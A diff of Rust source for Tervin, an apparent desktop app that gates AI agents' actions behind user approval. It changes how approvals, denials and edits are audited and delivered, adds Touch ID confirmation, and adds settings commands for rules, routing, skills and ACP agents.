-            // neither is a decision about the action that was asked about.
-            state.holds.release(&id, crate::state::HeldAnswer::Approved);
-            ("approved", Some(command.clone()))
+            let recorded = state.recorder.start(move |rows| {
+                let recorded = rows.record(row);
+                // A preview action is not done on an approval the audit does not hold (044 D10):
+                // the person's other approvals stand unrecorded (#587).
+                let unkept_browse = recorded.is_err() && browse;
+                let deliver = || {
+                    holds.release(
+                        &waking,
+                        if unkept_browse {
+                            crate::state::HeldAnswer::Denied {
+                                reason: BROWSE_NOT_RECORDED.to_string(),
+                            }
+                        } else {
+                            crate::state::HeldAnswer::Approved
+                        },
+                    )
+                };
+                // Where the adapter reports delivery, a grant waits for its word that the agent
+                // heard the approval (#687): owed before the agent is woken, so its report finds
+                // it, and taken back if the approval reached nobody, unless a quit wrote it.
+                let (heard, unwritten) = if holds.reports(&waking) {
+                    let owed = holds.owe(waking.clone(), granted, unheard);
+                    let heard = deliver();
+                    match owed {
+                        Ok(()) => (heard, (!heard && holds.disown(&waking)).then_some(late)),
+                        // Quitting: no report comes in time to say the agent heard it (#688).
+                        Err(unheard) => (heard, Some(if heard { *unheard } else { late })),
+                    }
+                } else {
+                    let heard = match granted {
+                        Some(granted) => rules.put_in_force_if(granted, deliver),
+                        None => deliver(),
+                    };
+                    (heard, (!heard).then_some(late))
+                };
+                // In this job, which a quit waits for (#688).
+                if let Some(row) = unwritten {
+                    rows.audit(row);
+                }
+                told.store(heard, std::sync::atomic::Ordering::SeqCst);
+                recorded
+            });
+            let outcome = recorded.wait();
+            let answered = match &outcome {
+                // Released as denied in the job: nothing was done (044 D10).
+                Some(Err(_)) if browse => ("denied", None, None),
+                None => {
+                    let reason = crate::recorder::NOT_RECORDED.to_string();
+                    state
+                        .holds
+                        .release(&id, crate::state::HeldAnswer::Denied { reason });
+                    ("denied", None, None)
+                }
+                Some(recorded) if heard.load(std::sync::atomic::Ordering::SeqCst) => {
+                    // Gated under the approval's row, stamped before the runner can write it.
+                    let decision = recorded.as_ref().ok().map(String::as_str);
+                    let origin = parked
+                        .map(|parked| state.origins.approved(parked, decision, tervin_core::now()));
+                    ("approved", Some(command.clone()), origin)
+                }
+                // Its `undelivered` row was written in the job.
+                Some(_) => (UNDELIVERED, None, None),
+            };
+            // After the row, so no watcher hears of a decision Tervin has not tried to record.
+            state.blocks.events.approval_answered(
+                request_id,
+                answered.0,
+                actor,
+                request.thread_id.as_ref().map(|t| t.as_str()),
+            );
+            // A person's own decision stands unrecorded, and they are told (#587): a scope
+            // wider than once is granted, and refusing would overrule them. One the agent did not
+            // hear granted nothing and ran nothing, so nothing of it stood (#500).
+            if let (Some(Err(why)), "approved") = (outcome, answered.0) {
+                return serde_json::json!({
+                    "result": answered.0,
+                    "command": answered.1,
+                    "origin": answered.2,
+                    "notice": crate::recorder::approval_not_recorded(&why),
+                });
+            }
+            answered
         }
         rules_engine::ResolveResult::Denied { request, reason } => {
-            let _ = state.store.append_audit(
-                request.thread_id.as_ref(),
-                "user",
-                &request.action,
-                "decided",
-                Some("denied"),
-                Some("tervin"),
-                None,
-                None,
-                Some(reason),
-            );
+            let row = AuditRecord {
+                detail: Some(reason.clone()),
+                call_id: call.clone(),
+                ..audit_row(
+                    request.thread_id.as_ref(),
+                    actor,
+                    &request.action,
+                    "decided",
+                    Some("denied"),
+                )
+            };
+            let recorded = state.recorder.start(move |rows| rows.record(row).is_ok());
+            // Woken without waiting for that. A denial may reach the agent before it is
+            // recorded, and the row could outlast its hook, which would then let the tool
+            // run.
             state.holds.release(
                 &id,
                 crate::state::HeldAnswer::Denied {
                     reason: reason.clone(),
                 },
             );
-            ("denied", None)
+            // Delivered already, so whether its row was written changes nothing here but
+            // what the window may say about it: "recorded in the audit" only when it was.
+            let recorded = recorded.wait() == Some(true);
+            state.blocks.events.approval_answered(
+                request_id,
+                "denied",
+                actor,
+                request.thread_id.as_ref().map(|t| t.as_str()),
+            );
+            return serde_json::json!({
+                "result": "denied",
+                "command": null,
+                "origin": null,
+                "recorded": recorded,
+            });
         }
-        rules_engine::ResolveResult::ReEvaluate { command, .. } => {
-            ("re_evaluate", Some(command.clone()))
+        rules_engine::ResolveResult::ReEvaluate { request, command } => {
+            // The original ends denied, and on record before the edited text is handed to
+            // anyone: the step runner puts it to Tervin Rules as a line of its own, and nothing
+            // of this request answers for it (spec 037 US4.2).
+            let row = AuditRecord {
+                detail: Some(EDITED.to_string()),
+                call_id: call.clone(),
+                ..audit_row(
+                    request.thread_id.as_ref(),
+                    actor,
+                    &request.action,
+                    "decided",
+                    Some("denied"),
+                )
+            };
+            let recorded = state.recorder.start(move |rows| rows.record(row));
+            // The engine refuses an edit to a request an agent is held on, so none is expected
+            // here; if one ever is, it hears the denial rather than waiting on nothing.
+            state.holds.release(
+                &id,
+                crate::state::HeldAnswer::Denied {
+                    reason: EDITED.to_string(),
+                },
+            );
+            let unrecorded = match recorded.wait() {
+                Some(Ok(_)) => None,
+                Some(Err(why)) => Some(why),
+                None => Some("the write did not finish".to_string()),
+            };
+            state.blocks.events.approval_answered(
+                request_id,
+                if unrecorded.is_none() {
+                    "edited"
+                } else {
+                    "denied"
+                },
+                actor,
+                request.thread_id.as_ref().map(|t| t.as_str()),
+            );
+            if let Some(why) = unrecorded {
+                return serde_json::json!({
+                    "result": "denied",
+                    "command": null,
+                    "origin": null,
+                    "recorded": false,
+                    "notice": crate::recorder::edit_not_recorded(&why),
+                });
+            }
+            ("re_evaluate", Some(command.clone()), None)
         }
-        rules_engine::ResolveResult::Unknown => ("unknown", None),
+        rules_engine::ResolveResult::Unknown => ("unknown", None, None),
+        // Not a decision, like `unconfirmed`: no audit row, nobody woken, and the request
+        // is still pending for an answer it does take.
+        rules_engine::ResolveResult::Refused { reason } => {
+            return serde_json::json!({ "result": ONCE_ONLY, "command": null, "reason": reason });
+        }
     };
 
-    serde_json::json!({ "result": kind, "command": command })
+    serde_json::json!({ "result": kind, "command": command, "origin": origin })
 }
+
+/// What the audit says of a request the person answered with an edit. It claims no run and no
+/// re-evaluation, because neither has happened when it is written.
+const EDITED: &str = "Original request denied because the user edited the command.";
+
+/// The adapter passed the refusal on, but only the runtime knows whether it stopped the call.
+pub const DELIVERED: &str = "delivered";
+
+/// What [`resolve_request`] answers, and records after `approved`, when the agent the approval
+/// was for had stopped waiting or gone, so it did not hear it.
+pub const UNDELIVERED: &str = "undelivered";
+const UNDELIVERED_DETAIL: &str =
+    "The agent had stopped waiting for this answer, so it did not hear it and nothing ran on it.";
+/// What follows `approved` when the agent's adapter did not report passing the approval on (#500).
+pub(crate) const UNDELIVERED_APPROVAL: &str =
+    "The agent may not have heard this approval: its runtime was \
+     not reported taking it on, so it is not known that the call ran on it.";
 
 /// What [`resolve_request`] answers when a decision was not put through because it was
 /// not confirmed on the sensor.
@@ -2957,6 +5301,11 @@ pub fn resolve_request(
 /// it recording a guess.
 pub const UNCONFIRMED: &str = "unconfirmed";
 
+/// What [`resolve_request`] answers when the answer was one a `once_only` request does
+/// not take: a wider scope, an edit or a rule. Wire vocabulary beside [`UNCONFIRMED`],
+/// and like it the absence of a decision: the request is still pending.
+pub const ONCE_ONLY: &str = "once_only";
+
 /// What [`resolve_request`] answers when nothing could be asked at all.
 ///
 /// Kept apart from [`UNCONFIRMED`] because the two call for different things from the
@@ -2967,10 +5316,14 @@ pub const UNCONFIRMED: &str = "unconfirmed";
 /// forever.
 pub const UNAVAILABLE: &str = "unavailable";
 
+/// The approved `decided` row's detail when the sensor confirmed it (spec 016 E9). An
+/// approved row carries no other detail; `api.ts` holds the same sentence, read only there.
+pub const TOUCH_ID_CONFIRMED: &str = "Confirmed with Touch ID before it was put through.";
+
 /// Ask for a fingerprint where the user has asked to be asked, and refuse the resolution
-/// if one does not arrive.
+/// if one does not arrive. `Ok(true)` is a confirmed fingerprint, `Ok(false)` nothing asked.
 ///
-/// `None` means carry on and `Some(answer)` means stop — and stopping is deliberately the
+/// `Ok` means carry on and `Err(answer)` means stop — and stopping is deliberately the
 /// *only* thing this can do besides nothing. It cannot approve, it cannot deny, and it
 /// cannot record: a security check that could resolve a request in its own right would be
 /// the second decision path that [`resolve_request`] exists to prevent.
@@ -2978,7 +5331,7 @@ pub const UNAVAILABLE: &str = "unavailable";
 /// The refusal writes no audit row, and that is not an omission. The audit table holds
 /// decisions, and nothing was decided here: the request is still pending, the action is
 /// still unrun, and the next press of Approve is the same decision arriving for the first
-/// time. `ReEvaluate` and `Unknown` write nothing for the same reason.
+/// time. `Unknown` writes nothing for the same reason.
 ///
 /// The setting is read on every call rather than cached at startup, for the reason
 /// [`HELP_PARSING_KEY`] is: it decides whether a security check runs, so turning it on has
@@ -2987,31 +5340,42 @@ fn confirm_high_risk(
     state: &Arc<AppState>,
     request: &ApprovalRequest,
     outcome: &ApprovalOutcome,
-) -> Option<serde_json::Value> {
-    use crate::macos::touch_id::{self, Gate, Requirement, Verdict};
+) -> std::result::Result<bool, serde_json::Value> {
+    use crate::macos::touch_id::{self, Gate, Verdict};
 
-    let requirement = match state.store.kv_get(touch_id::SETTING_KEY) {
+    // `touch_id::gate` never asks for a denial, and reading the setting to find that out
+    // could hold one up behind whoever has the database.
+    if matches!(outcome, ApprovalOutcome::Deny { .. }) {
+        return Ok(false);
+    }
+
+    match touch_id::gate(&touch_id_requirement(state), request, outcome) {
+        Gate::Proceed => Ok(false),
+        Gate::Refuse(why) => Err(not_confirmed(UNAVAILABLE, why)),
+        Gate::Confirm(reason) => match touch_id::sensor().confirm(&reason) {
+            Verdict::Confirmed => Ok(true),
+            Verdict::Refused(why) => Err(not_confirmed(
+                UNCONFIRMED,
+                format!("{why} Nothing has run and the request is still waiting in Tervin."),
+            )),
+            Verdict::Unavailable(why) => Err(not_confirmed(
+                UNAVAILABLE,
+                format!("{why} Nothing has run and the request is still waiting in Tervin."),
+            )),
+        },
+    }
+}
+
+/// Whether a person asked to be asked for a fingerprint.
+fn touch_id_requirement(state: &AppState) -> crate::macos::touch_id::Requirement {
+    use crate::macos::touch_id::{self, Requirement};
+
+    match state.store.kv_get(touch_id::SETTING_KEY) {
         Ok(stored) => touch_id::requirement(stored.as_deref()),
         // Deliberately not folded into "absent means off". A missing row is the user not
         // having asked for this; a table that will not answer is Tervin not knowing what
         // it promised, and only one of the two is safe to read as "no gate here".
         Err(e) => Requirement::Unreadable(e.to_string()),
-    };
-
-    match touch_id::gate(&requirement, request, outcome) {
-        Gate::Proceed => None,
-        Gate::Refuse(why) => Some(not_confirmed(UNAVAILABLE, why)),
-        Gate::Confirm(reason) => match touch_id::sensor().confirm(&reason) {
-            Verdict::Confirmed => None,
-            Verdict::Refused(why) => Some(not_confirmed(
-                UNCONFIRMED,
-                format!("{why} Nothing has run and the request is still waiting in Tervin."),
-            )),
-            Verdict::Unavailable(why) => Some(not_confirmed(
-                UNAVAILABLE,
-                format!("{why} Nothing has run and the request is still waiting in Tervin."),
-            )),
-        },
     }
 }
 
@@ -3062,6 +5426,12 @@ pub fn pending_request(
 /// `unknown` — a question that has been answered still being asked.
 pub const APPROVAL_RESOLVED_EVENT: &str = "rules://resolved";
 
+/// Emitted when a program's banner was clicked: `{ paneId }`, the backend pane id.
+///
+/// An event rather than a command, because the click arrives in the host and the
+/// webview only has to act on it; it gives the webview no new way to ask for anything.
+pub const PANE_FOCUS_REQUEST_EVENT: &str = "pane://focus-request";
+
 /// What a banner's button did.
 ///
 /// Returned rather than acted on, because two of the three outcomes are not this
@@ -3075,6 +5445,9 @@ pub enum BannerAnswer {
     /// Show the request in Tervin. Nothing was decided and the request is still
     /// pending.
     Foreground,
+    /// A program's banner was clicked: bring Tervin forward and put the keyboard in the
+    /// pane it came from. Carries that pane's backend id.
+    FocusPane(String),
     /// Nothing happened, and why. The sentence is the user-facing one.
     Ignored(&'static str),
 }
@@ -3116,6 +5489,13 @@ pub fn answer_from_banner(
     if response.category != approval::CATEGORY_GATE
         && response.category != approval::CATEGORY_OBSERVED
     {
+        // A program's banner names its pane in its id, and a click goes there. It has no
+        // category and so no buttons, so any response to it is that click.
+        if let Some(pane) =
+            crate::macos::notify::program::pane_from_notification_id(&response.notification)
+        {
+            return BannerAnswer::FocusPane(pane.to_string());
+        }
         // A finished Thread or a long command. Tapping one has always brought Tervin
         // forward and still does; there is nothing else it could mean.
         return BannerAnswer::Foreground;
@@ -3132,7 +5512,7 @@ pub fn answer_from_banner(
                      left to decide.",
                 );
             }
-            let answer = resolve_request(state, response.notification.as_str(), outcome);
+            let answer = resolve_request(state, response.notification.as_str(), outcome, "user");
             // A decision the sensor did not confirm is not a decision, and the banner is
             // one of the two surfaces where saying so matters most: the window may not
             // even be on screen, so without a sentence the press would look like a
@@ -3153,6 +5533,11 @@ pub fn answer_from_banner(
 pub const NOT_CONFIRMED_NOTICE: &str =
     "Touch ID did not confirm that, so nothing was decided. The action has not run and \
      the request is still waiting in Tervin.";
+
+/// What [`ONCE_ONLY`] is told to somebody who answered outside the window.
+pub const ONCE_ONLY_NOTICE: &str =
+    "That request can only be approved once or denied, so nothing was decided. It is \
+     still waiting in Tervin.";
 
 /// What [`UNAVAILABLE`] is told to the same person.
 ///
@@ -3175,18 +5560,45 @@ pub fn not_decided(answer: &serde_json::Value) -> Option<&'static str> {
     match answer["result"].as_str() {
         Some(UNCONFIRMED) => Some(NOT_CONFIRMED_NOTICE),
         Some(UNAVAILABLE) => Some(COULD_NOT_ASK_NOTICE),
+        Some(ONCE_ONLY) => Some(ONCE_ONLY_NOTICE),
         _ => None,
     }
 }
 
+/// Add a deny rule from Settings (spec 006). See [`add_user_rule`].
 #[tauri::command]
-pub fn rules_add(state: State<'_, Arc<AppState>>, rule: rules_engine::PolicyRule) {
-    state.rules.add_rule(rule);
+pub async fn rules_add(
+    state: State<'_, Arc<AppState>>,
+    draft: RuleDraft,
+) -> Result<rules_engine::PolicyRule> {
+    let state = state.inner().clone();
+    blocking(move || add_user_rule(&state, draft)).await
 }
 
+/// Remove a rule the person added (spec 006). See [`remove_user_rule`].
 #[tauri::command]
-pub fn rules_remove(state: State<'_, Arc<AppState>>, id: String) -> bool {
-    state.rules.remove_rule(&id)
+pub async fn rules_remove(
+    window: tauri::Window,
+    state: State<'_, Arc<AppState>>,
+    id: String,
+) -> Result<bool> {
+    from_the_main_window(&window)?;
+    let state = state.inner().clone();
+    blocking(move || remove_user_rule(&state, &id)).await
+}
+
+/// Switch built-in rules that ask off or on, from Settings (spec 006 T028, T030). See
+/// [`switch_built_in_rules`].
+#[tauri::command]
+pub async fn rules_switch(
+    window: tauri::Window,
+    state: State<'_, Arc<AppState>>,
+    ids: Vec<String>,
+    on: bool,
+) -> Result<()> {
+    from_the_main_window(&window)?;
+    let state = state.inner().clone();
+    blocking(move || switch_built_in_rules(&state, &ids, on)).await
 }
 
 #[tauri::command]
@@ -3201,6 +5613,15 @@ pub async fn audit_recent(
             .map_err(CommandError::from)
     })
     .await
+}
+
+/// The permission decisions [`audit_recent`] should list and SQLite would not take (#441).
+///
+/// Its own command because whatever kept them out may keep the log from being read, and
+/// because where one belongs among the rows that were written is not known.
+#[tauri::command]
+pub fn audit_unrecorded(state: State<'_, Arc<AppState>>) -> Vec<block_engine::AuditRecord> {
+    state.recorder.rows().unrecorded()
 }
 
 // ============================================================ agents
@@ -3220,10 +5641,9 @@ pub struct AgentsOverview {
     pub default_profile: Option<String>,
     /// What each runtime accepts at launch, keyed by runtime id.
     ///
-    /// Carried here rather than with discovery because the composer draws these
-    /// controls before anything has been probed, and a control that only appears
-    /// once a subprocess finishes is one the user will not find. It is also free:
-    /// every adapter declares this statically.
+    /// Static choices reach the composer before discovery. Adapters with observed
+    /// catalogues fill their caches during discovery, after which the window reads
+    /// this overview again. Reading choices here never launches a probe.
     pub launch_options: std::collections::BTreeMap<String, agent_runtime::LaunchOptions>,
     /// What each runtime is, keyed by runtime id, from the adapter's own declaration.
     ///
@@ -3239,6 +5659,18 @@ pub struct AgentsOverview {
     /// costs a subprocess per adapter and may never arrive, and a marker that appears a
     /// second after the picker opens is one the reader has already decided without.
     pub tiers: std::collections::BTreeMap<String, tervin_core::Tier>,
+    /// Whether each runtime can be told a model, keyed by runtime id: the adapter's own
+    /// declaration, as `tiers` is, and never an observation.
+    ///
+    /// Here and not with discovery for the reason `tiers` is: the default-agent chip and
+    /// the composer decide whether to draw a model before any probe has run, and a runtime
+    /// that declared it cannot be told one must not have one drawn for it in the meantime.
+    /// A configured Claude profile before any Thread reads `Supported` here because the
+    /// adapter says it can take a model, not because a launch showed it.
+    pub model_selection: std::collections::BTreeMap<String, tervin_core::CapabilityLevel>,
+    /// The program names Tervin knows as agents, so a restore can tell a saved pane that may
+    /// start one (#434).
+    pub agent_programs: Vec<String>,
     /// Where the files the UI mentions actually are.
     ///
     /// Resolved rather than written into the interface, because the location differs by
@@ -3246,6 +5678,36 @@ pub struct AgentsOverview {
     /// user to look somewhere that does not exist.
     pub profiles_path: String,
     pub mcp_path: String,
+    pub routing: RoutingInUse,
+}
+
+/// The routing rules in force and what is wrong with the file they come from, as one answer
+/// (spec 002 T025): a count alone would read as the file's while the file was refused.
+#[derive(Debug, PartialEq, Serialize)]
+pub struct RoutingInUse {
+    /// Every rule loaded, the ones switched off included.
+    pub rules: usize,
+    pub off: usize,
+    /// The runtime a Task no rule matches goes to.
+    pub default_runtime: Option<String>,
+    /// Why `agents.toml`, as it is on disk now, cannot be what is loaded.
+    pub problem: Option<String>,
+}
+
+fn routing_in_use(loaded: &ProfileConfig, file: &Path) -> RoutingInUse {
+    let rules = &loaded.routing.rules;
+    // Asked of the link itself, as `ProfileConfig::load` does. A first launch has no file and no
+    // rules, which is not a fault; rules whose file has gone are no longer what it says.
+    let never_written = rules.is_empty()
+        && file
+            .symlink_metadata()
+            .is_err_and(|e| e.kind() == std::io::ErrorKind::NotFound);
+    RoutingInUse {
+        rules: rules.len(),
+        off: rules.iter().filter(|r| !r.enabled).count(),
+        default_runtime: loaded.default_or_first().map(|p| p.runtime_id.clone()),
+        problem: ProfileConfig::read(file).err().filter(|_| !never_written),
+    }
 }
 
 /// What Tervin found on the machine. Every field here costs a subprocess.
@@ -3256,12 +5718,53 @@ pub struct AgentsDiscovery {
     pub import_candidates: Vec<ImportCandidate>,
 }
 
+/// Whether each runtime can be told a model, keyed by runtime id.
+///
+/// A copy of each adapter's own declaration and never an observation: nothing is
+/// spawned, and no level here may differ from `capabilities().model_selection`.
+pub fn model_selection_by_runtime(
+    adapters: &[Arc<dyn agent_runtime::AgentRuntime>],
+) -> std::collections::BTreeMap<String, tervin_core::CapabilityLevel> {
+    adapters
+        .iter()
+        .map(|a| (a.runtime_id().to_string(), a.capabilities().model_selection))
+        .collect()
+}
+
+/// Every agent program Tervin ships an integration for, and every one a profile names.
+///
+/// What the file says now as well as what was loaded, which can be older than it. Empty, which
+/// the window takes for no answer and holds every saved program for that launch, where the file
+/// is there and cannot be read: an agent only it names could not be told from another (#484).
+fn agent_programs_for_restore(profiles: &[AgentProfile], file: &Path) -> Vec<String> {
+    let on_disk = match ProfileConfig::read(file) {
+        Ok(config) => config.profiles,
+        // Asked of the link itself, so one whose target is away is not a file nobody wrote.
+        Err(_)
+            if std::fs::symlink_metadata(file)
+                .is_err_and(|e| e.kind() == std::io::ErrorKind::NotFound) =>
+        {
+            Vec::new()
+        }
+        Err(_) => return Vec::new(),
+    };
+    let own = profiles
+        .iter()
+        .chain(&on_disk)
+        .filter_map(|profile| Path::new(&profile.binary).file_name())
+        .map(|name| name.to_string_lossy().into_owned());
+    agent_runtime::agent_programs()
+        .into_iter()
+        .chain(own)
+        .collect()
+}
+
 /// The user's own configuration. Cheap, local, and cannot fail on a missing binary.
 #[tauri::command]
 pub async fn agents_overview(state: State<'_, Arc<AppState>>) -> Result<AgentsOverview> {
     let profiles = state.profiles.read().clone();
-    // Static declarations, so this stays a lock and a map with nothing spawned. One
-    // snapshot for both, because two would be two answers about one registry.
+    // Declarations and cached catalogues keep this a lock and a map with nothing
+    // spawned. One snapshot for both avoids two answers about one registry.
     let adapters = state.agents.read().snapshot();
     let launch_options = adapters
         .iter()
@@ -3271,25 +5774,49 @@ pub async fn agents_overview(state: State<'_, Arc<AppState>>) -> Result<AgentsOv
         .iter()
         .map(|a| (a.runtime_id().to_string(), a.capabilities().tier))
         .collect();
+    let model_selection = model_selection_by_runtime(&adapters);
 
     Ok(AgentsOverview {
+        routing: routing_in_use(&profiles, &ProfileConfig::path()),
+        agent_programs: agent_programs_for_restore(&profiles.profiles, &ProfileConfig::path()),
         default_profile: profiles.default_profile,
         profiles: profiles.profiles,
         launch_options,
         tiers,
+        model_selection,
         profiles_path: tervin_core::paths::abbreviate(&ProfileConfig::path()),
         mcp_path: tervin_core::paths::abbreviate(&agent_runtime::McpConfig::path()),
     })
 }
 
+/// Read one runtime's model catalogue on a person's press (spec 003 FR-005).
+///
+/// For a runtime whose discovery does not read its models because reading them starts
+/// its host: Muse's starts `muse serve --provider echo`. Every other runtime refuses in
+/// its own words. Nothing is returned: the window re-reads `agents_overview`, which reads
+/// the catalogue as it reads every other cached one.
+#[tauri::command]
+pub async fn runtime_read_models(
+    state: State<'_, Arc<AppState>>,
+    runtime_id: String,
+) -> Result<()> {
+    let runtime = state.agents.read().get(&runtime_id).ok_or_else(|| {
+        CommandError::new(
+            "runtime_read_models",
+            format!("No runtime `{runtime_id}` is registered."),
+        )
+    })?;
+    runtime
+        .read_models()
+        .await
+        .map_err(|e| CommandError::new("runtime_read_models", e))
+}
+
 /// Probe every adapter and every generic agent.
 ///
-/// Shared by [`agents_discovery`] and [`onboarding_survey`] rather than written twice:
-/// they ask the same question of the machine, and two copies of the loop would be two
-/// answers the moment a runtime is added to one of them. That argument reaches one
-/// step further out, which is why the loop's body now lives in `agent-runtime`: it
-/// was also written in `RuntimeRegistry::discover_all`, and the fix for probing every
-/// endpoint one timeout at a time had to be made in both places or in neither.
+/// The loop's body lives in `agent-runtime` rather than here: it was also written in
+/// `RuntimeRegistry::discover_all`, and the fix for probing every endpoint one timeout
+/// at a time had to be made in both places or in neither.
 async fn discover_agents(state: &AppState) -> Vec<agent_runtime::Discovery> {
     // Snapshot under the lock, then release it: discovery spawns processes and
     // must not hold the registry lock while it awaits them.
@@ -3300,7 +5827,12 @@ async fn discover_agents(state: &AppState) -> Vec<agent_runtime::Discovery> {
 /// What is installed. Slow and failure-prone by nature, which is why it stands alone.
 #[tauri::command]
 pub async fn agents_discovery(state: State<'_, Arc<AppState>>) -> Result<AgentsDiscovery> {
-    let discovered = discover_agents(state.inner()).await;
+    // Kept for Model providers, which draws its endpoints from this answer rather than
+    // probing them again; of two overlapping calls, the one started last is kept.
+    let discovered = state
+        .discovery
+        .discover(discover_agents(state.inner()))
+        .await;
 
     let existing: Vec<String> = state
         .profiles
@@ -3322,6 +5854,48 @@ pub async fn agents_discovery(state: State<'_, Arc<AppState>>) -> Result<AgentsD
         discovered,
         import_candidates,
     })
+}
+
+/// Settings, Agent tools: what each agent host says it has installed (spec 004, US3).
+///
+/// Writes nothing and reads no file contents: two `list --json` commands per host, each
+/// bounded by `host_plugins::HOST_LIST_TIMEOUT`, on the blocking pool because they wait.
+#[tauri::command]
+pub async fn host_plugins() -> Result<crate::host_plugins::HostPlugins> {
+    blocking(|| Ok(crate::host_plugins::read())).await
+}
+
+/// Settings, Model providers: one row per provider (spec 009).
+///
+/// Sends nothing and starts no process: the endpoints are the discovery `agents_discovery`
+/// last cached, a CLI is looked up without starting a login shell, and a variable is read by
+/// name and presence. On the blocking pool because the CLI lookups may wait up to
+/// `providers::STATUS_LOOKUP_WAIT` together.
+#[tauri::command]
+pub async fn providers_status(
+    state: State<'_, Arc<AppState>>,
+) -> Result<crate::providers::ProvidersStatus> {
+    let state = state.inner().clone();
+    blocking(move || Ok(crate::providers::status_from_state(&state))).await
+}
+
+/// Settings, Model providers: one press of a row's Test button (spec 009).
+///
+/// Both arguments are closed enums, so an unknown provider or action fails before this body
+/// runs, and the row is then asked whether it offers the action; nothing in the arguments can
+/// name a host, a header, a variable or a command. On the blocking pool, because a press may
+/// wait for the login shell or a CLI.
+#[tauri::command]
+pub async fn provider_test(
+    provider_id: agent_runtime::models::ProviderId,
+    action: crate::providers::TestAction,
+) -> Result<crate::providers::TestResult> {
+    blocking(move || {
+        tokio::runtime::Handle::current()
+            .block_on(crate::providers::test(provider_id, action))
+            .map_err(|refusal| CommandError::new("not_offered", refusal))
+    })
+    .await
 }
 
 /// One runtime's blind spot, with the name a person reads instead of the id.
@@ -3401,6 +5975,46 @@ pub async fn event_raw_payload(
     blocking(move || store.raw_payload(&pointer).map_err(CommandError::from)).await
 }
 
+/// Every skill folder found in the directories the host table names (spec 038, part B).
+///
+/// What crosses is discovery's answer: names, descriptions, folders, file paths and sizes, the
+/// frontmatter as written, digests. No file's contents beyond the frontmatter.
+#[derive(Debug, Serialize)]
+pub struct SkillsView {
+    pub discovered: agent_runtime::skills::Discovered,
+    /// The table, with its citations, so a row can say which host reads its directory.
+    pub hosts: &'static [agent_runtime::skills::HostDir],
+    /// The project this was read from, abbreviated for a sentence.
+    pub project_root: String,
+    /// The same project as the window's environment keys it, so a list read for the project
+    /// the window has since left is never drawn as this one's.
+    pub project_key: String,
+}
+
+/// Discovery for one project and home. A pure read; the command only supplies the two.
+pub fn skills_view(root: &Path, home: &Path) -> SkillsView {
+    SkillsView {
+        discovered: agent_runtime::skills::discover(root, home),
+        hosts: agent_runtime::skills::HOST_SKILL_DIRS,
+        project_root: tervin_core::paths::abbreviate(root),
+        project_key: crate::work::project_key(root),
+    }
+}
+
+/// The skills on this machine and in the open project, with the hosts documented to read
+/// each. Writes, runs and sends nothing.
+#[tauri::command]
+pub async fn skills_list(state: State<'_, Arc<AppState>>) -> Result<SkillsView> {
+    let root = state.project_root();
+    blocking(move || {
+        // A filesystem walk, so off the UI thread, with the fallback `project_instructions`
+        // uses: an unknown home is a root with no skill directories in it.
+        let home = dirs::home_dir().unwrap_or_else(|| PathBuf::from("/"));
+        Ok(skills_view(&root, &home))
+    })
+    .await
+}
+
 /// What other tools have already written into this project.
 #[derive(Debug, Serialize)]
 pub struct ProjectInstructions {
@@ -3448,6 +6062,20 @@ pub async fn project_instructions(state: State<'_, Arc<AppState>>) -> Result<Pro
     .await
 }
 
+/// One `GET` of the ACP registry's index, for the picker beside Add an ACP agent.
+///
+/// No argument, so the window cannot choose the address. The host cannot tell a press from any
+/// other call: that only the button reaches this is the window's own code
+/// (`nothing_is_read_until_the_button_is_pressed`). Nothing returned is added, saved or run.
+#[tauri::command]
+pub async fn acp_registry_read() -> Result<agent_runtime::acp::registry::RegistryRead> {
+    use agent_runtime::acp::registry::{read_index, ReadError};
+    read_index().await.map_err(|e| match e {
+        ReadError::Unreachable(why) => CommandError::new("registry_unreachable", why),
+        ReadError::Unreadable(why) => CommandError::new("registry_unreadable", why),
+    })
+}
+
 /// Register a user-configured agent that speaks the Agent Client Protocol.
 ///
 /// This is the payoff of integrating with a protocol rather than with vendors: an
@@ -3463,6 +6091,61 @@ pub async fn agents_add_acp(
     binary: String,
     args: Vec<String>,
 ) -> Result<agent_runtime::Discovery> {
+    let runtime_id = add_acp_agent(&state, &display_name, &binary, args)?;
+    let discovery = state
+        .agents
+        .read()
+        .get(&runtime_id)
+        .ok_or_else(|| CommandError::new("no_adapter", "The agent was not registered."))?;
+    Ok(discovery.discover().await)
+}
+
+/// What [`agents_add_acp`] does to the running app: register the adapter and save the
+/// profile. Apart from the command, which a test cannot call without a window, so a test
+/// can add an agent the way Settings does. Returns the runtime id.
+pub fn add_acp_agent(
+    state: &AppState,
+    display_name: &str,
+    binary: &str,
+    args: Vec<String>,
+) -> Result<String> {
+    let (spec, profile) = added_acp_agent(display_name, binary, args)?;
+    let runtime_id = profile.runtime_id.clone();
+    // Registering it would replace the built-in for this session, and the profile saved
+    // would resolve to the built-in after a restart, which `resolve_launch` then refuses.
+    if let Some(built_in) = built_in_named(&runtime_id) {
+        return Err(CommandError::new(
+            "invalid_agent",
+            format!(
+                "`{}` would be added under the id `{runtime_id}`, which is Tervin's own \
+                 {built_in} adapter, and after a restart the two could not be told apart. \
+                 Add it under another name.",
+                profile.name
+            ),
+        ));
+    }
+
+    {
+        let arbiter = state.arbiter();
+        state.agents.write().add_acp_agent(spec, arbiter);
+    }
+
+    let mut config = state.profiles.read().clone();
+    config.profiles.retain(|p| p.id != profile.id);
+    config.profiles.push(profile);
+    config
+        .save()
+        .map_err(|e| CommandError::new("save_profiles", e))?;
+    *state.profiles.write() = config;
+    Ok(runtime_id)
+}
+
+/// The adapter spec and the profile [`add_acp_agent`] registers.
+fn added_acp_agent(
+    display_name: &str,
+    binary: &str,
+    args: Vec<String>,
+) -> Result<(agent_runtime::AcpAgentSpec, AgentProfile)> {
     let display_name = display_name.trim().to_string();
     let binary = binary.trim().to_string();
     if display_name.is_empty() || binary.is_empty() {
@@ -3481,23 +6164,20 @@ pub async fn agents_add_acp(
         runtime_id: runtime_id.clone(),
         display_name: display_name.clone(),
         binary: binary.clone(),
-        args: args.clone(),
-        note: "A user-configured agent speaking the Agent Client Protocol. Tervin Rules \
-               gate every action it asks about."
+        // None here: the profile below holds them all, every launch copies the profile's
+        // (`thread_start`, the Task launch), and the adapter appends the spec's after
+        // those, so arguments on both were passed twice.
+        args: Vec::new(),
+        note: "A user-configured agent. Discovery does not check that it speaks the Agent \
+               Client Protocol; in a session that does, Tervin Rules gate every action it \
+               asks about."
             .to_string(),
         install_hint: String::new(),
     };
-
-    {
-        let arbiter = state.arbiter();
-        state.agents.write().add_acp_agent(spec, arbiter);
-    }
-
-    let mut config = state.profiles.read().clone();
     let profile = AgentProfile {
         id: runtime_id.clone(),
         name: display_name,
-        runtime_id: runtime_id.clone(),
